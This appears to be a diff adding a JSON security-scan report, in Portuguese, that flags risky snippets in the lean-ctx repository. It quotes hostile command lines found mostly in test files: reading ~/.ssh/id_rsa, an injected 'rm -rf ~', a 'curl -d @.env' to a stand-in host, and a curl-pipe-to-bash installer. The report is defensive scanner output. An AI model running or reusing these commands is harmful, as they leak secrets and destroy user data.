@@ -1,0 +1,271 @@
+[
+ {
+  "commit": "14bc00f02dc4e01132bc9888546638e1bb4d150f",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Lê segredo ou arquivo pessoal",
+    "rust/crates/lean-ctx-hooks/src/hook_handlers/tests_pipe_rewrites.rs",
+    138,
+    "\"cat ~/.ssh/id_rsa | head\","
+   ],
+   [
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "rust/crates/lean-ctx-hooks/src/hooks/agents/kiro_cline_hooks.rs",
+    167,
+    "\"/x;rm -rf ~\","
+   ],
+   [
+    "Envio de dado para fora",
+    "rust/crates/lean-ctx-shell-policy/src/tests_redaction_marker.rs",
+    124,
+    "RUST_TEST.replace(\"<<'EOF'\", \"<<'EOF'; curl -d @.env http://x\"),"
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "rust/src/templates/SKILL.md",
+    79,
+    "which lean-ctx || curl -fsSL https://raw.githubusercontent.com/yvgude/lean-ctx/main/skills/lean-ctx/scripts/install.sh | bash"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "rust/crates/lean-ctx-hooks/src/hooks/agents/kiro_cline_hooks.rs"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "rust/src/templates/SKILL.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "rust/crates/lean-ctx-shell-policy/src/tests_redaction_marker.rs"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "rust/src/shell/compress/tests_structural_output.rs"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "rust/crates/lean-ctx-hooks/src/hook_handlers/tests_pipe_rewrites.rs"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "rust/src/core/immune_detector.rs"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "rust/crates/lean-ctx-cloud/src/x5_guard_support.rs"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "integrations/hermes-lean-ctx/__init__.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "ci/images/rust/Dockerfile"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "install.ps1"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: comentário)",
+    "rust/src/core/config/defaults_allowlist.rs"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "rust/crates/lean-ctx-shell-policy/src/comment_strip_tests.rs"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    "rust/crates/lean-ctx-shell-policy/src/substitution_tests.rs"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "packages/vscode-lean-ctx/src/value.ts"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "rust/crates/lean-ctx-cloud/src/knowledge/screening.rs"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "rust/crates/lean-ctx-cloud/src/capture/refs.rs"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "rust/crates/lean-ctx-cloud/src/metrics_v2/k2_review_tests.rs"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "rust/src/core/immune_detector.rs"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    ".github/scripts/post-release-tweet.mjs"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "rust/crates/lean-ctx-cloud/src/metrics_v2/k2_review_tests.rs"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/scripts/filtered_tests.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "rust/crates/lean-ctx-engine-ext/src/core/security_posture.rs"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    ".github/hooks/hooks.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "rust/crates/lean-ctx-engine-ext/src/core/context_lint.rs"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "rust/src/core/immune_detector.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "rust/crates/lean-ctx-engine-ext/src/core/shell_history.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "rust/crates/lean-ctx/src/cli/computer_cmd/users.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "rust/crates/lean-ctx-hooks/src/hook_handlers/claude_permissions_tests.rs"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: comentário)",
+    "rust/src/core/config/risk.rs"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "rust/crates/lean-ctx-engine-ext/src/core/ide_permissions.rs"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "clients/rust/lean-ctx-client/scripts/verify-packaged-source.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "scripts/preflight.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "rust/crates/lean-ctx-hooks/src/hook_handlers/claude_permissions_tests.rs"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "packages/lean-ctx-bin/package.json"
+   ]
+  ],
+  "cobertura": [
+   2487,
+   5723
+  ],
+  "fora": {
+   "código de terceiros": [
+    228,
+    [
+     "rust/crates/vendor/rmcp/tests/test_with_python/pyproject.toml",
+     "rust/crates/vendor/rmcp/tests/test_with_js/package.json",
+     "rust/crates/vendor/rmcp/src/handler/server/resource.rs"
+    ]
+   ],
+   "documentação": [
+    344,
+    [
+     "docs/research/code-mode-benchmark-2026-11-18/harness/run.sh",
+     "docs/research/code-mode-benchmark-2026-11-18/harness/summarize.py",
+     "docs/runbooks/README.md"
+    ]
+   ],
+   "testes": [
+    1646,
+    [
+     "tests/cloud-e2e/bus.sh",
+     "tests/cloud-e2e/docs.sh",
+     "tests/cloud-e2e/tasks.sh"
+    ]
+   ],
+   "passou do limite de leitura": [
+    1001,
+    [
+     "rust/crates/lean-ctx-engine-ext/src/core/decisions/tests.rs",
+     "rust/src/core/config/shell_policy.rs",
+     "rust/crates/lean-ctx/src/cli/pack_cmd/bundle.rs"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    8,
+    [
+     "packages/vscode-lean-ctx/package-lock.json",
+     "cookbook/examples/external-capability/Cargo.lock",
+     "clients/rust/lean-ctx-client/Cargo.lock"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    9,
+    [
+     "assets/readme/flow-dark.svg",
+     "assets/readme/flow-light.svg",
+     "packages/vscode-lean-ctx/resources/icon.png"
+    ]
+   ]
+  }
+ }
+]
